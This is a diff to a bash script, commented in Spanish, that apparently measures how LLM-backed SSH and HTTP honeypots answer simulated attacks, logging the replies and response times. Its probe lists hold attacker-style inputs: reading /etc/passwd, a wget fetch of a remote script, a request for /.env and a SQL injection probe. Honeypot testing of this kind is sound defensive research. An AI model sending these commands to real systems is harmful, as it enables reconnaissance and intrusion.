@@ -18,28 +18,53 @@ CMDS=("whoami" "id" "uname -a" "hostname" "cat /etc/passwd" "ls -la /var/www"
       "ps aux" "netstat -tulpn" "cat /etc/os-release" "wget http://198.51.100.7/x.sh")
 PATHS=("/" "/wp-login.php" "/admin" "/.env" "/phpinfo.php" "/api/v1/shipments?id=1'")
 
+TOTAL=$(( ${#SSH_TARGETS[@]} * ${#CMDS[@]} + ${#HTTP_TARGETS[@]} * ${#PATHS[@]} ))
+N=0
+T0=$(date +%s)
+
+# Una línea por prueba: [n/total] honeypot protocolo prueba ... tiempo resultado
+progress() { N=$((N + 1)); printf '  [%2d/%d] %-10s %-4s %-34s ' "$N" "$TOTAL" "$1" "$2" "${3:0:34}"; }
+result()   { printf '%6.1f s  %s\n' "$1" "$2"; }
+snippet()  { printf '%s' "$1" | tr -s '\r\n\t' '   ' | cut -c1-40; }
+
+echo "  $TOTAL pruebas. Las de Beelzebub (SSH) y Galah (HTTP) las responde el LLM: 5-30 s cada una."
+echo
+
 for t in "${SSH_TARGETS[@]}"; do
   IFS=: read -r name ip port <<< "$t"
   for c in "${CMDS[@]}"; do
+    progress "$name" ssh "$c"
     start=$(date +%s.%N)
     resp=$(timeout 60 sshpass -p "$PASS" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
-           -p "$port" "root@$ip" "$c" </dev/null 2>&1)
+           -o LogLevel=ERROR -o ConnectTimeout=10 -p "$port" "root@$ip" "$c" </dev/null 2>&1)
+    rc=$?
     end=$(date +%s.%N)
-    jq -nc --arg hp "$name" --arg cmd "$c" --arg out "$resp" \
-       --argjson t "$(python3 -c "print(round($end-$start,3))")" \
-       '{honeypot:$hp, proto:"ssh", input:$cmd, output:$out, seconds:$t}' >> "$OUT/ssh.jsonl"
+    secs=$(python3 -c "print(round($end-$start,3))")
+    if   [ $rc -eq 124 ];       then st="TIMEOUT (60 s)"
+    elif [ -z "${resp//[[:space:]]/}" ]; then st="respuesta vacía"
+    else st="$(snippet "$resp")"; fi
+    result "$secs" "$st"
+    jq -nc --arg hp "$name" --arg cmd "$c" --arg out "$resp" --argjson rc "$rc" --argjson t "$secs" \
+       '{honeypot:$hp, proto:"ssh", input:$cmd, output:$out, exit_code:$rc, seconds:$t}' >> "$OUT/ssh.jsonl"
   done
 done
 
 for t in "${HTTP_TARGETS[@]}"; do
   name=${t%%:*}; url=${t#*:}
   for p in "${PATHS[@]}"; do
-    curl -s -o "$OUT/body.tmp" -w '%{http_code} %{time_total}' "$url$p" > "$OUT/meta.tmp" || true
+    progress "$name" http "$p"
+    : > "$OUT/body.tmp"
+    curl -s -m 130 -o "$OUT/body.tmp" -w '%{http_code} %{time_total}' "$url$p" > "$OUT/meta.tmp" || true
     read -r code secs < "$OUT/meta.tmp"
+    if [ "$code" = "000" ]; then st="sin respuesta"; else st="HTTP $code  $(snippet "$(cat "$OUT/body.tmp")")"; fi
+    result "$secs" "$st"
     jq -nc --arg hp "$name" --arg path "$p" --arg code "$code" --argjson t "$secs" \
        --rawfile body "$OUT/body.tmp" \
        '{honeypot:$hp, proto:"http", input:$path, status:$code, seconds:$t, output:$body}' >> "$OUT/http.jsonl"
   done
 done
+
+echo
+echo "  Terminado en $(( $(date +%s) - T0 )) s."
 rm -f "$OUT"/*.tmp
 echo "[+] Resultados en $OUT (ssh.jsonl, http.jsonl)"
